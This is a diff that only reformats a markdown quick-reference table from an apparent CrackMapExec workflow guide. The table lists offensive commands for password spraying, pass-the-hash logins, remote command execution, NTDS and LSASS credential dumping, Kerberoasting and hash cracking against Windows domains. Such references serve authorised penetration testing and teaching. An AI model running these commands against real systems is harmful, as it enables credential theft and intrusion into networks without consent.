@@ -560,27 +560,27 @@ COMPREHENSIVE CME WORKFLOW
 
 # ⚡ 08 — QUICK REFERENCE
 
-| Goal | Exact Command Syntax |
-|---|---|
-| **Anonymous Auth** | `cme smb <target> -u 'nop' -p ''` |
-| **Hash Auth** | `cme smb <target> -u <user> -H <NTLM_HASH>` |
-| **Kerberos Auth** | `cme smb <FQDN> -u <user> --kerberos` |
-| **Safe Spray** | `cme smb <target> -u <users> -p <passs> --no-bruteforce` |
-| **Continue Spray** | `cme smb <target> -u <user> -p <pass> --continue-on-success` |
-| **RID Brute** | `cme smb <target> -u <user> -p <pass> --rid-brute 5000` |
-| **Spider Plus** | `cme smb <target> -u <user> -p <pass> -M spider_plus -o READ_ONLY=false` |
-| **CMD Exec** | `cme smb <target> -u <user> -p <pass> -x "whoami"` |
-| **PS Exec** | `cme smb <target> -u <user> -p <pass> -X "Get-Process"` |
-| **Exec Method** | `cme smb <target> -u <user> -p <pass> -x "whoami" --exec-method smbexec` |
-| **Dump NTDS** | `cme smb <DC_IP> -u <user> -p <pass> --ntds vss` |
-| **Dump LSASS** | `cme smb <target> -u <user> -p <pass> -M nanodump` |
-| **Kerberoast** | `cme ldap <FQDN> -u <user> -p <pass> --kerberoasting out.txt` |
-| **ASREPRoast** | `cme ldap <FQDN> -u <user> -p <pass> --asreproast out.txt` |
-| **Hashcat Kerb** | `hashcat -m 13100 out.txt /usr/share/wordlists/rockyou.txt --force` |
-| **Hashcat ASREP** | `hashcat -m 18200 out.txt /usr/share/wordlists/rockyou.txt --force` |
-| **MSSQL Privesc**| `cme mssql <target> -u <user> -p <pass> -M mssql_priv -o ACTION=privesc` |
-| **Export JSON** | `cme smb <target> ... --export $(pwd)/out.txt && sed -i "s/'/\"/g" out.txt` |
-| **Clean Slinky** | `cme smb <target> ... -M slinky -o SERVER=IP NAME=file.lnk CLEAN=YES` |
+| Goal               | Exact Command Syntax                                                        |
+| ------------------ | --------------------------------------------------------------------------- |
+| **Anonymous Auth** | `cme smb <target> -u 'nop' -p ''`                                           |
+| **Hash Auth**      | `cme smb <target> -u <user> -H <NTLM_HASH>`                                 |
+| **Kerberos Auth**  | `cme smb <FQDN> -u <user> --kerberos`                                       |
+| **Safe Spray**     | `cme smb <target> -u <users> -p <passs> --no-bruteforce`                    |
+| **Continue Spray** | `cme smb <target> -u <user> -p <pass> --continue-on-success`                |
+| **RID Brute**      | `cme smb <target> -u <user> -p <pass> --rid-brute 5000`                     |
+| **Spider Plus**    | `cme smb <target> -u <user> -p <pass> -M spider_plus -o READ_ONLY=false`    |
+| **CMD Exec**       | `cme smb <target> -u <user> -p <pass> -x "whoami"`                          |
+| **PS Exec**        | `cme smb <target> -u <user> -p <pass> -X "Get-Process"`                     |
+| **Exec Method**    | `cme smb <target> -u <user> -p <pass> -x "whoami" --exec-method smbexec`    |
+| **Dump NTDS**      | `cme smb <DC_IP> -u <user> -p <pass> --ntds vss`                            |
+| **Dump LSASS**     | `cme smb <target> -u <user> -p <pass> -M nanodump`                          |
+| **Kerberoast**     | `cme ldap <FQDN> -u <user> -p <pass> --kerberoasting out.txt`               |
+| **ASREPRoast**     | `cme ldap <FQDN> -u <user> -p <pass> --asreproast out.txt`                  |
+| **Hashcat Kerb**   | `hashcat -m 13100 out.txt /usr/share/wordlists/rockyou.txt --force`         |
+| **Hashcat ASREP**  | `hashcat -m 18200 out.txt /usr/share/wordlists/rockyou.txt --force`         |
+| **MSSQL Privesc**  | `cme mssql <target> -u <user> -p <pass> -M mssql_priv -o ACTION=privesc`    |
+| **Export JSON**    | `cme smb <target> ... --export $(pwd)/out.txt && sed -i "s/'/\"/g" out.txt` |
+| **Clean Slinky**   | `cme smb <target> ... -M slinky -o SERVER=IP NAME=file.lnk CLEAN=YES`       |
 
 ---
 
